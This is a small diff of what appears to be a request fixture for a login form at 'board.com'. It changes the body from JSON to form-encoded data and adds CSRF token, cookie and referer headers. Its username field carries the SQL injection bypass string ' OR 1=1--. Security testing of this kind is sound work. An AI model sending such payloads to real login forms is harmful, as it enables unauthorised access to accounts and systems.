@@ -1,7 +1,10 @@
 {
-  "body": "{\"username\": \"' OR 1=1--\", \"password\": \"anything\"}",
+  "body": "csrfmiddlewaretoken=RWBqdDLnGWZL2ljwVsUzZqjEXCaKVMLWd60GAuQUr2mYqRsQuvGepzkbwkMtm5p4&username=%27+OR+1%3D1--&password=anything",
   "headers": {
-    "Content-Type": "application/json"
+    "Content-Type": "application/x-www-form-urlencoded",
+    "Cookie": "csrftoken=5KGmcacthIUUDZ8X027zSfj66IanEArUrU5Cz1h02Oh71vhhz5TeiokDFqM65T52",
+    "Origin": "http://board.com",
+    "Referer": "http://board.com/accounts/login/"
   },
   "host": "board.com",
   "method": "POST",
